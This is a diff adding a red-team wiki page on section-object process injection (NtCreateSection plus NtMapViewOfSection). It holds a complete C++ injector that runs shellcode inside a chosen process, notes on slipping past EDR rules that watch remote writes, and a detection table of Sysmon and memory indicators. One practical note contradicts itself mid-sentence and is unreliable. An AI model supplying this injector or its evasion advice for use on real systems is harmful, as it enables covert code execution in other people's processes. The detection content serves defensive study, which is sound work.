@@ -1,6 +1,201 @@
 ---
 title: "NtMapViewOfSection Injection"
-wip: true
-icon: Construction
+description: "Section-object injection: map the same physical pages into the target and execute without VirtualAllocEx or WriteProcessMemory"
 ---
 
+## Theory
+
+**Section-object injection** uses the Windows section object as the transport for code. Instead of allocating a private buffer in the target and writing to it with `WriteProcessMemory`, the injector creates a section, maps a read/write view into itself, maps a read/execute view into the target, and writes the shellcode through its own view. Both views refer to the same physical pages, so the bytes written locally appear at the remote view - with no remote write API in the call chain.
+
+The technique is also called **NtCreateSection + NtMapViewOfSection injection** after the two native APIs at its centre. It is a close relative of [process hollowing](/redteam/weapon/code-and-process-injection/process-hollowing), which maps and unmaps image sections, and of [module stomping](/redteam/weapon/code-and-process-injection/module-stomping-shellcode-injection), which writes into an already-mapped image.
+
+### The API chain
+
+```
+NtCreateSection(SEC_COMMIT, PAGE_EXECUTE_READWRITE)
+   │
+   ├─ NtMapViewOfSection(local process, PAGE_READWRITE)
+   │
+   ├─ OpenProcess(target)
+   │
+   ├─ NtMapViewOfSection(target, PAGE_EXECUTE_READ)
+   │
+   ├─ memcpy(local view, shellcode)
+   │
+   └─ RtlCreateUserThread(target, remote view)
+```
+
+The section is **pagefile-backed**: `NtCreateSection` is called with a `NULL` file handle and `SEC_COMMIT`, so the pages are backed by the paging file rather than a DLL or executable on disk. The local view is writable; the remote view is execute/read. The two views share the same physical pages, which is what makes the local `memcpy` visible in the target.
+
+### Why the split permissions matter
+
+The section itself is created with `PAGE_EXECUTE_READWRITE`, but neither view is RWX: the writer sees `PAGE_READWRITE`, the executor sees `PAGE_EXECUTE_READ`. That avoids leaving a private RWX allocation in the target, which is one of the strongest injection indicators. It does not make the technique invisible: the remote view is still an executable region not backed by a file, and the thread that runs it is still a new thread in the target.
+
+### Image-backed variant
+
+`NtCreateSection` can also create an image section from a file (`SEC_IMAGE`, with a valid file handle) and map it into the target with `NtMapViewOfSection`. The image is mapped as an image, but it is **not registered as a module** in the target's PEB, and the loader does not run its imports or `DllMain`. The injector then calls the image's entry point (or an exported function) through `RtlCreateUserThread`. This is useful for DLLs that are already position-independent or for code that can run before imports are resolved; for a normal DLL, the [reflective loader](/redteam/weapon/code-and-process-injection/reflective-dll-injection) is usually the better fit. `SEC_IMAGE_NO_EXECUTE` is a related option: it maps the image without execute permission and without invoking load-image notifications, which makes it a staging primitive rather than a direct-execution one.
+
+### ATT&CK mapping
+
+MITRE ATT&CK classifies the technique under **[T1055 - Process Injection](https://attack.mitre.org/techniques/T1055/)**. Mapping a PE image as a section also matches **T1055.002 - Portable Executable Injection**; injecting raw shellcode through a pagefile-backed section is the parent technique.
+
+## Practice
+
+### Pagefile-backed section injection (C++)
+
+The following code creates a shared section, maps a writable view locally, maps an executable view in the target, writes shellcode through the local view, and starts a remote thread at the remote view.
+
+```cpp
+#include <windows.h>
+#include <winternl.h>
+#include <iostream>
+#include <string>
+#include <cstring>
+
+// Native APIs and constants not exposed by winternl.h.
+using pNtCreateSection = NTSTATUS (NTAPI*)(
+    PHANDLE, ACCESS_MASK, POBJECT_ATTRIBUTES, PLARGE_INTEGER,
+    ULONG, ULONG, HANDLE);
+
+using pNtMapViewOfSection = NTSTATUS (NTAPI*)(
+    HANDLE, HANDLE, PVOID*, ULONG_PTR, SIZE_T,
+    PLARGE_INTEGER, PSIZE_T, ULONG, ULONG, ULONG);
+
+using pRtlCreateUserThread = NTSTATUS (NTAPI*)(
+    HANDLE, PSECURITY_DESCRIPTOR, BOOLEAN, ULONG, SIZE_T, SIZE_T,
+    PVOID, PVOID, PHANDLE, PCLIENT_ID);
+
+unsigned char shellcode[] = {
+    0xfc, 0x48, 0x83, 0xe4, 0xf0, 0xe8, 0xc0, 0x00, 0x00, 0x00
+    // ... full payload ...
+};
+
+int main(int argc, char* argv[]) {
+    if (argc != 2) {
+        std::cerr << "usage: injector.exe <pid>\n";
+        return 1;
+    }
+
+    DWORD pid = static_cast<DWORD>(std::stoul(argv[1]));
+    SIZE_T viewSize = sizeof(shellcode);
+    LARGE_INTEGER sectionSize{};
+    sectionSize.QuadPart = viewSize;
+
+    HMODULE ntdll = GetModuleHandleW(L"ntdll.dll");
+    auto NtCreateSection = reinterpret_cast<pNtCreateSection>(
+        GetProcAddress(ntdll, "NtCreateSection"));
+    auto NtMapViewOfSection = reinterpret_cast<pNtMapViewOfSection>(
+        GetProcAddress(ntdll, "NtMapViewOfSection"));
+    auto RtlCreateUserThread = reinterpret_cast<pRtlCreateUserThread>(
+        GetProcAddress(ntdll, "RtlCreateUserThread"));
+
+    HANDLE hSection = nullptr;
+    NTSTATUS status = NtCreateSection(
+        &hSection,
+        SECTION_MAP_READ | SECTION_MAP_WRITE | SECTION_MAP_EXECUTE,
+        nullptr, &sectionSize, PAGE_EXECUTE_READWRITE, SEC_COMMIT, nullptr);
+    if (status != 0) {
+        std::cerr << "NtCreateSection failed: 0x" << std::hex << status << "\n";
+        return 1;
+    }
+
+    // Writable view in the injector.
+    PVOID localView = nullptr;
+    status = NtMapViewOfSection(
+        hSection, GetCurrentProcess(), &localView, 0, 0, nullptr,
+        &viewSize, 2 /* ViewUnmap */, 0, PAGE_READWRITE);
+    if (status != 0) {
+        std::cerr << "local NtMapViewOfSection failed: 0x" << std::hex << status << "\n";
+        return 1;
+    }
+
+    // Executable view in the target.
+    HANDLE hProcess = OpenProcess(
+        PROCESS_CREATE_THREAD | PROCESS_QUERY_INFORMATION |
+        PROCESS_VM_OPERATION  | PROCESS_VM_READ,
+        FALSE, pid);
+    if (!hProcess) {
+        std::cerr << "OpenProcess failed: " << GetLastError() << "\n";
+        return 1;
+    }
+
+    PVOID remoteView = nullptr;
+    status = NtMapViewOfSection(
+        hSection, hProcess, &remoteView, 0, 0, nullptr,
+        &viewSize, 2 /* ViewUnmap */, 0, PAGE_EXECUTE_READ);
+    if (status != 0) {
+        std::cerr << "remote NtMapViewOfSection failed: 0x" << std::hex << status << "\n";
+        return 1;
+    }
+
+    // The views share physical pages: writing locally writes remotely.
+    std::memcpy(localView, shellcode, sizeof(shellcode));
+
+    HANDLE hThread = nullptr;
+    status = RtlCreateUserThread(
+        hProcess, nullptr, FALSE, 0, 0, 0,
+        remoteView, nullptr, &hThread, nullptr);
+    if (status != 0) {
+        std::cerr << "RtlCreateUserThread failed: 0x" << std::hex << status << "\n";
+        return 1;
+    }
+
+    WaitForSingleObject(hThread, INFINITE);
+
+    CloseHandle(hThread);
+    CloseHandle(hProcess);
+    CloseHandle(hSection);
+    return 0;
+}
+```
+
+<Callout type="warn">
+
+`viewSize` must be at least as large as the shellcode. `NtMapViewOfSection` can round the view up to the section granularity, but it will not make a view larger than the section. For a payload larger than a few kilobytes, set the section size and view size explicitly and keep them consistent.
+
+</Callout>
+
+### What the target sees
+
+From the target's perspective, the executable memory is a mapped section. Virtual-memory queries show a mapped view, but the backing file name is empty because the section is pagefile-backed. The executing thread starts at an address inside that view, with no module and no file on disk behind it. That is the signature to hunt for.
+
+### Practical notes
+
+* **No `WriteProcessMemory`.** The absence of a remote write is the point of the technique. If an EDR only watches remote writes, the local `memcpy` is invisible to it.
+* **Access rights.** `NtMapViewOfSection` needs `PROCESS_VM_OPERATION` on the target, but unlike `WriteProcessMemory` it does **not** need `PROCESS_VM_WRITE`. A detection rule that only looks for the write right will miss this technique.
+* **Section handle.** The section handle is valid in the injector; the target only needs the mapped view. Close the handle after mapping if you do not need to map more views.
+* **Remote thread.** `RtlCreateUserThread` is a native API; `CreateRemoteThread` cannot start at an address in a pagefile-backed section that has no module? It can, but `RtlCreateUserThread` avoids the Win32 wrapper. Both create a thread.
+* **Bitness.** The shellcode must match the target architecture. The injector and target can differ if the section mapping and thread creation are done by a helper of the right bitness.
+* **Protection.** A PPL or protected process rejects `OpenProcess`; the technique does not bypass process protection.
+
+### Related techniques
+
+[DLL injection](/redteam/weapon/code-and-process-injection/dll-injection) uses the normal loader; [reflective DLL injection](/redteam/weapon/code-and-process-injection/reflective-dll-injection) implements its own loader; [module stomping](/redteam/weapon/code-and-process-injection/module-stomping-shellcode-injection) overwrites an existing module; and [APC injection](/redteam/weapon/code-and-process-injection/ntqueueapcthread-and-nttestalert-shellcode-execution) is an alternative execution trigger to `RtlCreateUserThread`.
+
+## Detection
+
+| Indicator | Source |
+|---|---|
+| Remote thread created in the target | Sysmon event **8** (CreateRemoteThread): `StartAddress` inside a mapped section, `StartModule` / `StartFunction` empty |
+| Executable memory not backed by a file | Memory scan; `NtQueryVirtualMemory` shows a mapped view with no file name (pagefile-backed section) |
+| Section object created and mapped into another process | ETW/EDR telemetry for `NtCreateSection` and `NtMapViewOfSection`; handle auditing for section objects |
+| Process opened with VM operation + thread creation, **without** VM write | Sysmon event **10** (ProcessAccess): `GrantedAccess` containing `0x0008` (VM_OPERATION), `0x0002` (CREATE_THREAD), `0x0400` (QUERY_INFORMATION), `0x0010` (VM_READ); the absence of `0x0020` (VM_WRITE) is characteristic |
+| No remote `WriteProcessMemory` despite executable code | The absence of a remote write is itself a signal when combined with a new thread in unbacked executable memory |
+| Image-backed section not present in the PEB | Compare `EnumProcessModules` with mapped image views; a manually mapped image has no loader entry |
+
+<Callout type="info">
+
+The strongest discriminator is the **backing** of the executable region. Private RWX memory, a pagefile-backed section, and a file-backed image all look executable, but they have different memory-manager signatures. Query the region, not just the thread.
+
+</Callout>
+
+## Resources
+
+<ResourceCard href="https://www.ired.team/offensive-security/code-injection-process-injection/ntcreatesection-+-ntmapviewofsection-code-injection" title="NtCreateSection + NtMapViewOfSection Code Injection | Red Team Notes" description="www.ired.team" />
+<ResourceCard href="https://learn.microsoft.com/en-us/windows-hardware/drivers/ddi/wdm/nf-wdm-ntcreatesection" title="NtCreateSection function | Microsoft Learn" description="learn.microsoft.com" />
+<ResourceCard href="https://learn.microsoft.com/en-us/windows-hardware/drivers/ddi/wdm/nf-wdm-ntmapviewofsection" title="NtMapViewOfSection function | Microsoft Learn" description="learn.microsoft.com" />
+<ResourceCard href="https://attack.mitre.org/techniques/T1055/" title="Process Injection, T1055 - MITRE ATT&CK" description="attack.mitre.org" />
+
+<Card href="/redteam/weapon/code-and-process-injection/createremotethread-injection" title="CreateRemoteThread Injection" />
+<Card href="/redteam/weapon/code-and-process-injection/process-hollowing" title="Process Hollowing" />
+<Card href="/redteam/weapon/code-and-process-injection/module-stomping-shellcode-injection" title="Module Stomping Shellcode Injection" />
